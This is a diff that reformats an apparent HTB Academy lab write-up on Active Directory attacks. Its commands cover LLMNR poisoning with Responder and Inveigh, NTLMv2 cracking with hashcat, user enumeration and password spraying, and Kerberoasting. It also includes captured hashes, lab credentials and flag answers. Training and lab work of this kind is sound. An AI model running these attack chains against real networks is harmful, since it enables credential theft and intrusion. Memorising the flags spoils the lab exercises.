@@ -64,8 +64,7 @@ ssh <username>@<target-IP>
 and then we will be requested to enter the password.
 For windows – we will use xfreerdp with the command:
 ```bash
-xfreerdp /v:<Target IP> /u:<username> /p:<password>
-/dynamic-resolution
+xfreerdp /v:<Target IP> /u:<username> /p:<password> /dynamic-resolution
 ```
 
 Throughout the module, those steps will be referred as 'login to the
@@ -75,19 +74,21 @@ otherwise *
 
 Initial Enumeration
 External Recon and Enumeration Principles:
-Question: While looking at inlanefreights public records; A flag can be seen.
-```bash
-Find the flag and submit it. ( format == HTB{******} )
-```
-Answer:  HTB{5Fz6UPNUFFzqjdg0AzXyxCjMZ}
-Method: we will search on google the string:
+> **Lab Question**: While looking at inlanefreights public records; A flag can be seen. ```bash Find the flag and submit it. ( format == HTB{******} ) ```
+>
+> **Flag / Answer**: `HTB{5Fz6UPNUFFzqjdg0AzXyxCjMZ}`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+We will search on google the string:
 'intext:"HTB{" inurl:inlanefreight.com' – we are told the string is in format of
 'HTB{**}', by necessarily the substring 'intext:"HTB{' will appear.
 
 
 So we search that string within the url 'inlanefreight.com' (its google patterned
 search).
-Lets search:
+Let's search:
 
 After several results we see this:
 
@@ -100,13 +101,13 @@ Somewhere within the page – we see this:
 this result was here. But that was not the answer. *
 
 ![Figure 2.1 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p002_01.png)
-*_Figure 2.1 — Lab execution and output verification (Page 2)_*
+*Figure 2.1 — Lab execution and output verification (Page 2)*
 
 ![Figure 2.2 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p002_02.jpg)
-*_Figure 2.2 — Lab execution and output verification (Page 2)_*
+*Figure 2.2 — Lab execution and output verification (Page 2)*
 
 ![Figure 2.3 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p002_03.png)
-*_Figure 2.3 — Lab execution and output verification (Page 2)_*
+*Figure 2.3 — Lab execution and output verification (Page 2)*
 
 
 ### Initial Enumeration of the Domain
@@ -118,7 +119,7 @@ this result was here. But that was not the answer. *
 
 #### Technical Methodology & Exploit Execution:
 
-lets rehearse what is Common name – common name is an attribute
+let's rehearse what is Common name – common name is an attribute
 of Active directory object that represents the object, it parts of the attribute
 'DN'- distinguished name which purpose is to make the object distinguishable
 from other objects.
@@ -130,7 +131,7 @@ nmap -A 172.16.5.5
 ```
 the '-A' flag performs deeper investigation of open ports, one of which at
 certain cases is service enumeration.
-Now lets observe on the scan results:
+Now let's observe on the scan results:
 
 We can find the common name on the LDAP (lightweight directory access
 protocol). We can find further evidences here:
@@ -138,10 +139,10 @@ protocol). We can find further evidences here:
 and here:
 
 ![Figure 3.1 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p003_01.jpg)
-*_Figure 3.1 — Lab execution and output verification (Page 3)_*
+*Figure 3.1 — Lab execution and output verification (Page 3)*
 
 ![Figure 3.2 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p003_02.jpg)
-*_Figure 3.2 — Lab execution and output verification (Page 3)_*
+*Figure 3.2 — Lab execution and output verification (Page 3)*
 
 
 > **Lab Question (Page 4)**: What host is running "Microsoft SQL Server 2019 15.00.2000.00"? (IP address, not Resolved name)
@@ -153,7 +154,11 @@ and here:
 
 we will run the following sequence of commands:
 First command:
+
+```bash
 touch alive_hosts.txt
+```
+
 the 'touch' command creates a file of 'alive_hosts.txt'.
 The next command would be 'fping' network scanning tool, for that we need
 the network address and subnet mask, we will obtain that with
@@ -168,10 +173,10 @@ We can observe that the network address is '17216.4.0' and the netmask is
 Now that we have that, we can run the 'fping':
 
 ![Figure 4.1 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p004_01.jpg)
-*_Figure 4.1 — Lab execution and output verification (Page 4)_*
+*Figure 4.1 — Lab execution and output verification (Page 4)*
 
 ![Figure 4.2 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p004_02.jpg)
-*_Figure 4.2 — Lab execution and output verification (Page 4)_*
+*Figure 4.2 — Lab execution and output verification (Page 4)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -186,13 +191,13 @@ alive_host.txt, and filter the results for the 4 lines relevant to the string
 "Microsoft SQL Server 2019":
 
 ![Figure 5.1 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p005_01.png)
-*_Figure 5.1 — Lab execution and output verification (Page 5)_*
+*Figure 5.1 — Lab execution and output verification (Page 5)*
 
 ![Figure 5.2 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p005_02.jpg)
-*_Figure 5.2 — Lab execution and output verification (Page 5)_*
+*Figure 5.2 — Lab execution and output verification (Page 5)*
 
 ![Figure 5.3 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p005_03.jpg)
-*_Figure 5.3 — Lab execution and output verification (Page 5)_*
+*Figure 5.3 — Lab execution and output verification (Page 5)*
 
 
 ### LLMNR/NBT-NS Poisoning - from Linux
@@ -212,7 +217,7 @@ the command:
 ```bash
 sudo responder -I ens224
 ```
-first lets explain what is responder: responder is a tool that sends fake response
+first let's explain what is responder: responder is a tool that sends fake response
 packets of LLMNR or NBT-NS protocols (which serve as more localized – smaller
 scale) DNS protocols.
 The fake packets purpose is to make victims hosts on the network thinking we
@@ -222,7 +227,7 @@ Now that's explained we run the tool:
 Request packets is being captured and fake response are being sent:
 
 ![Figure 6.1 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p006_01.jpg)
-*_Figure 6.1 — Lab execution and output verification (Page 6)_*
+*Figure 6.1 — Lab execution and output verification (Page 6)*
 
 
 > **Lab Question (Page 7)**: [SMB] NTLMv2-SSP Hash: backupagent::INLANEFREIGHT:8303f5af0f4a7186:D227F8678FD5415C BD0351E4B60D8788:0101000000000000005797B8CDC7DA018AC49B9E96B 7E4270000000002000800420054004B00440001001E00570049004E002D0 044004D00500051005400330051004600340052004100040034005700490 04E002D0044004D005000510054003300510046003400520041002E00420 054004B0044002E004C004F00430041004C0003001400420054004B00440 02E004C004F00430041004C0005001400420054004B0044002E004C004F0 0430041004C0007000800005797B8CDC7DA0106000400020000000800300 0300000000000000000000000003000000E7AC24EAEDFD6B815AACF9223A 6A5F985235F3D4C8538B5A6B6CF1941DBA52F0A001000000000000000000 000000000000000000900220063006900660073002F003100370032002E0 0310036002E0035002E003200320035000000000000000000
@@ -231,10 +236,10 @@ Request packets is being captured and fake response are being sent:
 {: .prompt-info }
 
 ![Figure 7.1 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p007_01.jpg)
-*_Figure 7.1 — Lab execution and output verification (Page 7)_*
+*Figure 7.1 — Lab execution and output verification (Page 7)*
 
 ![Figure 7.2 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p007_02.jpg)
-*_Figure 7.2 — Lab execution and output verification (Page 7)_*
+*Figure 7.2 — Lab execution and output verification (Page 7)*
 
 
 > **Lab Question (Page 8)**: Crack the hash for the previous account and submit the cleartext password as your answer.
@@ -258,10 +263,10 @@ hashcat -m 5600 hash_backuagent.txt rockyou.txt
 after some metadata presentation, it will crack the hash and display the result:
 
 ![Figure 8.1 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p008_01.jpg)
-*_Figure 8.1 — Lab execution and output verification (Page 8)_*
+*Figure 8.1 — Lab execution and output verification (Page 8)*
 
 ![Figure 8.2 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p008_02.jpg)
-*_Figure 8.2 — Lab execution and output verification (Page 8)_*
+*Figure 8.2 — Lab execution and output verification (Page 8)*
 
 
 > **Lab Question (Page 9)**: Run Responder and obtain an NTLMv2 hash for the user wley. Crack the hash using Hashcat and submit the user's password as your answer.
@@ -295,10 +300,10 @@ hashcat -m 5600 hash_wley.txt rockyou.txt
 ) – and in the same manner we get this:
 
 ![Figure 9.1 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p009_01.jpg)
-*_Figure 9.1 — Lab execution and output verification (Page 9)_*
+*Figure 9.1 — Lab execution and output verification (Page 9)*
 
 ![Figure 9.2 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p009_02.jpg)
-*_Figure 9.2 — Lab execution and output verification (Page 9)_*
+*Figure 9.2 — Lab execution and output verification (Page 9)*
 
 
 ### LLMNR/NBT-NS Poisoning - from Windows
@@ -320,12 +325,13 @@ We open PowerShell on ADMINISTRATOR, and run the sequence of commands:
 cd C:\Tools\
 ```
 
-```bash
+```powershell
 Import-Module .\Inveigh.ps1
 ```
 
-Invoke-Inveigh -NBNS Y -LLMNR Y -HTTP Y -HTTPS Y -SMB Y -
-ConsoleOutput Y -FileOutput Y
+```powershell
+Invoke-Inveigh -NBNS Y -LLMNR Y -HTTP Y -HTTPS Y -SMB Y -ConsoleOutput Y -FileOutput Y
+```
 *the first command assumes that Inveigh is located within Tools folders *
 As soon as Inveigh is invoked – we get a stream on network traffic:
 
@@ -337,10 +343,10 @@ Stop-Inveigh
 the console*
 
 ![Figure 10.1 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p010_01.png)
-*_Figure 10.1 — Lab execution and output verification (Page 10)_*
+*Figure 10.1 — Lab execution and output verification (Page 10)*
 
 ![Figure 10.2 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p010_02.jpg)
-*_Figure 10.2 — Lab execution and output verification (Page 10)_*
+*Figure 10.2 — Lab execution and output verification (Page 10)*
 
 
 The program captured 'svc_qualys' hash, and stored it in Inveigh-NTLMv2.txt:
@@ -362,7 +368,11 @@ D496A34C425613648F16E07F240556DE891A4D810A00100000000000000000000000
 now we need to crack the hash – we will use the same tool and method used
 to crack the hash obtained from 'listener' on the Linux equivalent of the
 question (on pwnbox - paste the hash to a file,download rockyou.txt, run
+
+```bash
 hashcat, get the cracked plaintext password. The procedure was presented in
+```
+
 detail in the Linux LLMNR/NBT-NS Poisoning section, I will not repeat them on
 the windows instance):
 ```bash
@@ -370,10 +380,10 @@ hashcat -m 5600 hash_svc_qualys.txt rockyou.txt
 ```
 
 ![Figure 11.1 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p011_01.png)
-*_Figure 11.1 — Lab execution and output verification (Page 11)_*
+*Figure 11.1 — Lab execution and output verification (Page 11)*
 
 ![Figure 11.2 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p011_02.jpg)
-*_Figure 11.2 — Lab execution and output verification (Page 11)_*
+*Figure 11.2 — Lab execution and output verification (Page 11)*
 
 
 ### Enumerating & Retrieving Password Policies
@@ -385,12 +395,19 @@ hashcat -m 5600 hash_svc_qualys.txt rockyou.txt
 
 #### Technical Methodology & Exploit Execution:
 
-Question: What is the minPwdLength set to in the INLANEFREIGHT.LOCAL
-domain? (One number)
-Answer: 8
-Method: Method 1: we will use ldapsearch:
-ldapsearch -h 172.16.5.5 -x -b "DC=INLANEFREIGHT,DC=LOCAL" -
-s sub "*" | grep -m 1 -B 10 pwdHistoryLength
+> **Lab Question**: What is the minPwdLength set to in the INLANEFREIGHT.LOCAL domain? (One number)
+>
+> **Flag / Answer**: `8`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+Method 1: we will use ldapsearch:
+
+```bash
+ldapsearch -h 172.16.5.5 -x -b "DC=INLANEFREIGHT,DC=LOCAL" -s sub "*" | grep -m 1 -B 10 pwdHistoryLength
+```
+
 we basically run ldap query to obtain as much data as possible from the
 domain 'INLANEFREIGHT.LOCAL', from the machine 172.16.5.5 (which we know
 is active from previous questions) – and from the results display the password
@@ -401,18 +418,21 @@ and domains:
 First we will use 'nmap -sV' to confirm the target system is of Windows OS:
 
 ![Figure 12.1 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p012_01.png)
-*_Figure 12.1 — Lab execution and output verification (Page 12)_*
+*Figure 12.1 — Lab execution and output verification (Page 12)*
 
 ![Figure 12.2 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p012_02.jpg)
-*_Figure 12.2 — Lab execution and output verification (Page 12)_*
+*Figure 12.2 — Lab execution and output verification (Page 12)*
 
 ![Figure 12.3 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p012_03.jpg)
-*_Figure 12.3 — Lab execution and output verification (Page 12)_*
+*Figure 12.3 — Lab execution and output verification (Page 12)*
 
 
 #### Technical Methodology & Exploit Execution:
 
+```bash
 enum4linux-ng -P 172.16.5.5 -oA ilfreight
+```
+
 it will run enumeration on the same target and the same domain:
 and somewhere within the results we will get to this:
 
@@ -437,16 +457,16 @@ this method assumes we have a valid user's credentials –
 avazquez:Password123 in this case. We run it:
 
 ![Figure 13.1 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p013_01.jpg)
-*_Figure 13.1 — Lab execution and output verification (Page 13)_*
+*Figure 13.1 — Lab execution and output verification (Page 13)*
 
 ![Figure 13.2 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p013_02.jpg)
-*_Figure 13.2 — Lab execution and output verification (Page 13)_*
+*Figure 13.2 — Lab execution and output verification (Page 13)*
 
 ![Figure 13.3 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p013_03.jpg)
-*_Figure 13.3 — Lab execution and output verification (Page 13)_*
+*Figure 13.3 — Lab execution and output verification (Page 13)*
 
 ![Figure 13.4 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p013_04.png)
-*_Figure 13.4 — Lab execution and output verification (Page 13)_*
+*Figure 13.4 — Lab execution and output verification (Page 13)*
 
 
 ### Password Spraying - Making a Target User List
@@ -461,8 +481,11 @@ avazquez:Password123 in this case. We run it:
 First, we will ssh login to the target Linux machine (ATTACK01 host).
 Then we will 'kerbrute tool' (active directory enumeration tool) to run the
 command:
-kerbrute userenum -d inlanefreight.local --dc 172.16.5.5
-/opt/jsmith.txt
+
+```bash
+kerbrute userenum -d inlanefreight.local --dc 172.16.5.5 /opt/jsmith.txt
+```
+
 the command runs user enumeration on the domain 'inlanefreight.local' with
 using valid user's credential in its disposal, from 'jsmith.txt' wordlist for
 bruteforce tactics:
@@ -471,7 +494,7 @@ After some valid username displays – the total number of valid usernames is
 presented.
 
 ![Figure 14.1 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p014_01.jpg)
-*_Figure 14.1 — Lab execution and output verification (Page 14)_*
+*Figure 14.1 — Lab execution and output verification (Page 14)*
 
 
 ### Internal Password Spraying - from Linux
@@ -484,15 +507,17 @@ presented.
 #### Technical Methodology & Exploit Execution:
 
 we will first improve a bit the command from last question to:
-kerbrute userenum -d inlanefreight.local --dc 172.16.5.5
-/opt/jsmith.txt | awk '{print $NF}' | cut -d '@' -f 1 >
-valid_users.txt
+
+```bash
+kerbrute userenum -d inlanefreight.local --dc 172.16.5.5 /opt/jsmith.txt | awk '{print $NF}' | cut -d '@' -f 1 > valid_users.txt
+```
 *we isolate the username itself from the output format (which can be seen in
 the last picture of the previous question's method).
 Alternatively, we can use ldapsearch for the exact same purpose:
-ldapsearch -h 172.16.5.5 -x -b "DC=INLANEFREIGHT,DC=LOCAL" -
-s sub "(&(objectclass=user))"  | grep sAMAccountName: | cut
--f2 -d" " > valid_users.txt
+
+```bash
+ldapsearch -h 172.16.5.5 -x -b "DC=INLANEFREIGHT,DC=LOCAL" -s sub "(&(objectclass=user))"  | grep sAMAccountName: | cut -f2 -d" " > valid_users.txt
+```
 
 either way now the 'valid_users.txt' looks something like this:
 
@@ -506,10 +531,10 @@ on it on the target '172.16.5.5' (DC1):
 There are 3 results, we simply take the one which begins with 's'
 
 ![Figure 15.1 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p015_01.jpg)
-*_Figure 15.1 — Lab execution and output verification (Page 15)_*
+*Figure 15.1 — Lab execution and output verification (Page 15)*
 
 ![Figure 15.2 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p015_02.jpg)
-*_Figure 15.2 — Lab execution and output verification (Page 15)_*
+*Figure 15.2 — Lab execution and output verification (Page 15)*
 
 
 ### Internal Password Spraying - from Windows
@@ -525,12 +550,15 @@ First, we will xfreerdp login to the target Windows machine.
 Then, we will need to use 'DomainPasswordSpray' – which serves the same
 purpose as the 'rpcclient' for password spraying, but for Windows OS.
 We open PowerShell, and run the sequence of commands:
-```bash
+```powershell
 cd C:\Tools\
 Import-Module .\DomainPasswordSpray.ps1
 ```
 
+```powershell
 Invoke-DomainPasswordSpray -Password Winter2022 -OutFile
+```
+
 spray_success -ErrorAction SilentlyContinue
 
 And the program starts to run, firstly, it will create list of users to spray:
@@ -542,13 +570,13 @@ Confirm by enter 'y', and the spraying will begin:
 the execution found the user 'dbranch' with the password 'Winter2022'.
 
 ![Figure 16.1 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p016_01.jpg)
-*_Figure 16.1 — Lab execution and output verification (Page 16)_*
+*Figure 16.1 — Lab execution and output verification (Page 16)*
 
 ![Figure 16.2 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p016_02.jpg)
-*_Figure 16.2 — Lab execution and output verification (Page 16)_*
+*Figure 16.2 — Lab execution and output verification (Page 16)*
 
 ![Figure 16.3 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p016_03.jpg)
-*_Figure 16.3 — Lab execution and output verification (Page 16)_*
+*Figure 16.3 — Lab execution and output verification (Page 16)*
 
 
 ### Credentialed Enumeration - from Linux
@@ -576,9 +604,14 @@ course 0x492 in hexadecimal is equal to 1170 in decimal.
 RID is a unique utilized by Windows to track and identify objects – it is basically
 somewhat weaker, more localized version of the SID.
 
-Question: What is the membercount: of the "Interns" group?
-Answer: 10
-Method: we will use 'crackmapexec' – active directory enumartion and
+> **Lab Question**: What is the membercount: of the "Interns" group?
+>
+> **Flag / Answer**: `10`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+We will use 'crackmapexec' – active directory enumeration and
 ```bash
 exploitation tool:
 sudo crackmapexec smb 172.16.5.5 -u forend -p Klmcargo2 --
@@ -589,13 +622,13 @@ target server, using the credentials of the valid user 'forend:Klmcargo2' for
 groups data. Then we will filter for 'Interns' group to be displayed:
 
 ![Figure 17.1 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p017_01.jpg)
-*_Figure 17.1 — Lab execution and output verification (Page 17)_*
+*Figure 17.1 — Lab execution and output verification (Page 17)*
 
 ![Figure 17.2 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p017_02.png)
-*_Figure 17.2 — Lab execution and output verification (Page 17)_*
+*Figure 17.2 — Lab execution and output verification (Page 17)*
 
 ![Figure 17.3 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p017_03.jpg)
-*_Figure 17.3 — Lab execution and output verification (Page 17)_*
+*Figure 17.3 — Lab execution and output verification (Page 17)*
 
 
 ### Credentialed Enumeration - from Windows
@@ -628,13 +661,13 @@ It can be found in 'C:\Tools\BloodHound-GUI':
 Open it, the default credentials will be automatically processed
 
 ![Figure 18.1 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p018_01.jpg)
-*_Figure 18.1 — Lab execution and output verification (Page 18)_*
+*Figure 18.1 — Lab execution and output verification (Page 18)*
 
 ![Figure 18.2 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p018_02.png)
-*_Figure 18.2 — Lab execution and output verification (Page 18)_*
+*Figure 18.2 — Lab execution and output verification (Page 18)*
 
 ![Figure 18.3 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p018_03.jpg)
-*_Figure 18.3 — Lab execution and output verification (Page 18)_*
+*Figure 18.3 — Lab execution and output verification (Page 18)*
 
 
 (however for emergency the credentials are neo4j:HTB_@cademy_stdnt!),
@@ -655,13 +688,13 @@ Boolean attribute that indicates whether the user has a Service Principal Name
 of an SPN allows the Kerberos service ticket to be requested.
 
 ![Figure 19.1 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p019_01.png)
-*_Figure 19.1 — Lab execution and output verification (Page 19)_*
+*Figure 19.1 — Lab execution and output verification (Page 19)*
 
 ![Figure 19.2 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p019_02.png)
-*_Figure 19.2 — Lab execution and output verification (Page 19)_*
+*Figure 19.2 — Lab execution and output verification (Page 19)*
 
 ![Figure 19.3 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p019_03.png)
-*_Figure 19.3 — Lab execution and output verification (Page 19)_*
+*Figure 19.3 — Lab execution and output verification (Page 19)*
 
 
 Another method would be to search on the filter 'domain:'
@@ -678,13 +711,13 @@ rather than graph, for higher quantity of results. Which is a very big downside
 of 'Bloodhound' graphical interface *
 
 ![Figure 20.1 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p020_01.jpg)
-*_Figure 20.1 — Lab execution and output verification (Page 20)_*
+*Figure 20.1 — Lab execution and output verification (Page 20)*
 
 ![Figure 20.2 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p020_02.png)
-*_Figure 20.2 — Lab execution and output verification (Page 20)_*
+*Figure 20.2 — Lab execution and output verification (Page 20)*
 
 ![Figure 20.3 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p020_03.jpg)
-*_Figure 20.3 — Lab execution and output verification (Page 20)_*
+*Figure 20.3 — Lab execution and output verification (Page 20)*
 
 
 > **Lab Question (Page 21)**: What PowerView function allows us to test if a user has administrative access to a local or remote host?
@@ -694,30 +727,39 @@ of 'Bloodhound' graphical interface *
 
 #### Technical Methodology & Exploit Execution:
 
-Question: Run Snaffler and hunt for a readable web config file. What is the
-name of the user in the connection string within the file?
-Answer: sa
-Method: we run the Snaffler command:
+> **Lab Question**: Run Snaffler and hunt for a readable web config file. What is the name of the user in the connection string within the file?
+>
+> **Flag / Answer**: `sa`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+We run the Snaffler command:
 .\Snaffler.exe  -d INLANEFREIGHT.LOCAL -s -v data
 And during execution this xml string will appear:
 
 We take the uid property → 'sa'
 
-Question: What is the password for the database user?
-Answer: ILFREIGHTDB01!
-Method: in the same method in the previous question, just after the 'uid'
+> **Lab Question**: What is the password for the database user?
+>
+> **Flag / Answer**: `ILFREIGHTDB01!`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+In the same method in the previous question, just after the 'uid'
 property, the password is displayed.
 *note – not sure how and why makes it true, method will be updated upon
 encountering further explanation *
 
 ![Figure 21.1 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p021_01.png)
-*_Figure 21.1 — Lab execution and output verification (Page 21)_*
+*Figure 21.1 — Lab execution and output verification (Page 21)*
 
 ![Figure 21.2 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p021_02.png)
-*_Figure 21.2 — Lab execution and output verification (Page 21)_*
+*Figure 21.2 — Lab execution and output verification (Page 21)*
 
 ![Figure 21.3 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p021_03.jpg)
-*_Figure 21.3 — Lab execution and output verification (Page 21)_*
+*Figure 21.3 — Lab execution and output verification (Page 21)*
 
 
 ### Living Off the Land
@@ -731,24 +773,36 @@ encountering further explanation *
 
 First, we will xfreerdp login to the target Windows machine.
 Then – we run on powershell the following command:
+
+```powershell
 Get-MpComputerStatus | findstr "AMProductVersion"
+```
+
 This command we use will get details about the anti-malware software
 (Microsoft Protection Computer status), and from here we filter in the AM –
 Anti Malware version.
 
 
-Question: What domain user is explicitly listed as a member of the local
-Administrators group on the target host?
-Answer: adunn
-Method: we run the powershell command:
+> **Lab Question**: What domain user is explicitly listed as a member of the local Administrators group on the target host?
+>
+> **Flag / Answer**: `adunn`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+We run the powershell command:
+
+```powershell
 Get-LocalGroupMember -Group "Administrators"
+```
+
 And we select the non-trivial name
 
 ![Figure 22.1 — Lab execution and output verification (Page 22)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p022_01.png)
-*_Figure 22.1 — Lab execution and output verification (Page 22)_*
+*Figure 22.1 — Lab execution and output verification (Page 22)*
 
 ![Figure 22.2 — Lab execution and output verification (Page 22)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p022_02.jpg)
-*_Figure 22.2 — Lab execution and output verification (Page 22)_*
+*Figure 22.2 — Lab execution and output verification (Page 22)*
 
 
 > **Lab Question (Page 23)**: Utilizing techniques learned in this section, find the flag hidden in the description field of a disabled account with administrative privileges. Submit the flag as the answer.
@@ -771,7 +825,7 @@ usual 'INLANEFRIEHGT.LOCAL'. we also set the 'userAccountCtonrol' for 2
 it was not built with direct accordance of the section instructions *
 
 ![Figure 23.1 — Lab execution and output verification (Page 23)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p023_01.jpg)
-*_Figure 23.1 — Lab execution and output verification (Page 23)_*
+*Figure 23.1 — Lab execution and output verification (Page 23)*
 
 
 ### Kerberoasting - from Linux
@@ -786,7 +840,11 @@ it was not built with direct accordance of the section instructions *
 First, we login to the target Linux machine.
 Now, we will use the python script-based tool GetUserSPNs
 Now, to get 'SAPService' TGS ticket, we will use the command:
+
+```bash
 GetUserSPNs.py -dc-ip 172.16.5.5 INLANEFREIGHT.LOCAL/dbranch
+```
+
 -request-user SAPService
 We are requesting 'SAPService' ticket value in the name of 'dbranch', whose
 password of course we discovered in a previous question:
@@ -806,7 +864,7 @@ outputfile.txt' option, at the end – have the results in a file within the att
 machine.
 
 ![Figure 24.1 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p024_01.png)
-*_Figure 24.1 — Lab execution and output verification (Page 24)_*
+*Figure 24.1 — Lab execution and output verification (Page 24)*
 
 
 > **Lab Question (Page 25)**: What powerful local group on the Domain Controller is the SAPService user a member of?
@@ -817,32 +875,33 @@ machine.
 #### Technical Methodology & Exploit Execution:
 
 we will use ldapsearch:
-ldapsearch -x -H ldap://172.16.5.5 -D
-"SAPService@INLANEFREIGHT.LOCAL" -w '!SapperFi2' -b
-"dc=INLANEFREIGHT,dc=LOCAL"
-"(member=CN=SAPService,CN=Users,DC=INLANEFREIGHT,DC=LOCAL)"
+
+```bash
+ldapsearch -x -H ldap://172.16.5.5 -D "SAPService@INLANEFREIGHT.LOCAL" -w '!SapperFi2' -b "dc=INLANEFREIGHT,dc=LOCAL" "(member=CN=SAPService,CN=Users,DC=INLANEFREIGHT,DC=LOCAL)"
+```
+
 dn
 a bit explanation on the parameters:
 
 ![Figure 25.1 — Lab execution and output verification (Page 25)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p025_01.jpg)
-*_Figure 25.1 — Lab execution and output verification (Page 25)_*
+*Figure 25.1 — Lab execution and output verification (Page 25)*
 
 ![Figure 25.2 — Lab execution and output verification (Page 25)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p025_02.jpg)
-*_Figure 25.2 — Lab execution and output verification (Page 25)_*
+*Figure 25.2 — Lab execution and output verification (Page 25)*
 
 
 The most relevant parameter in our case is the 'dn' – which returns
-distinguished names of the groups, lets run it:
+distinguished names of the groups, let's run it:
 
 There was a single result – 'Account Operators'.  (the part in the bottom of the
 picture is search references, when we get there meaning we are done with the
 results display).
 
 ![Figure 26.1 — Lab execution and output verification (Page 26)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p026_01.png)
-*_Figure 26.1 — Lab execution and output verification (Page 26)_*
+*Figure 26.1 — Lab execution and output verification (Page 26)*
 
 ![Figure 26.2 — Lab execution and output verification (Page 26)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p026_02.jpg)
-*_Figure 26.2 — Lab execution and output verification (Page 26)_*
+*Figure 26.2 — Lab execution and output verification (Page 26)*
 
 
 ### Kerberoasting - from Windows
@@ -856,50 +915,57 @@ results display).
 
 First, we will xfreerdp login to our target Windows machine.
 Then we will run the powershell commands:
-```bash
+```powershell
 cd C:\Tools\
 Import-Module .\PowerView.ps1
-```
 $spn = "vmware/inlanefreight.local"
-$serviceAccount = Get-DomainObject -LDAPFilter
-"(servicePrincipalName=$spn)"
